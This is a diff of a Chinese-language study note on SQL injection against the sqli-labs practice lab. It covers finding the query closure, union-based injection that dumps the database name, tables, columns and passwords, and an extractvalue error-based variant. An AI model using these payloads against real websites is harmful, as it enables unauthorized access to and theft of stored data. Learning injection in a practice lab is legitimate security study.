@@ -18,7 +18,7 @@ tags: ["notes"]
 ## 2.开始注入！
 通过报错等等尝试得到闭合方式后，就可以开始注入了
 #### 1. 联合查询注入
-公式化注入
+查询结果回显时的公式化注入
 以less1举例
 1. 先确定列数和回显位
 ```
@@ -32,14 +32,18 @@ tags: ["notes"]
 ?id=-1' union select 1,2,3 --+   页面出现 2 和 3，确定回显位
 ```
 2. 查库查表查列查数据
-我已启动
-使用union进行联合查询
+根据刚才得到的列数和回显位，使用union进行联合查询
 ```
-?id=-1' union select 1,2,database() --+  得到库名
-?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+  得到表名
-?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='刚刚查到的表名' --+  得到列名
-?id=-1' union select 1,2,password from users where id=1 --+  得到要查的东西
+?id=-1' union select 1,2,database() --+    得到库名security
+?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+    得到表名email等等等等
+?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='刚刚查到的表名' --+    得到列名
+?id=-1' union select 1,2,password from users where id=1 --+    得到要查的东西
 ```
 #### 2.报错注入
 联合查询注入的简单升级版，适用于查询结果不回显的情况
-只需将`union`
+只需将 `union <查询语句...>` 
+变成 `and extractvalue(1, concat(0x7e, (<查询语句>), 0x7e))`，让回显在报错里即可
+
+#### 3.OUTFILE
+
+以less7举例
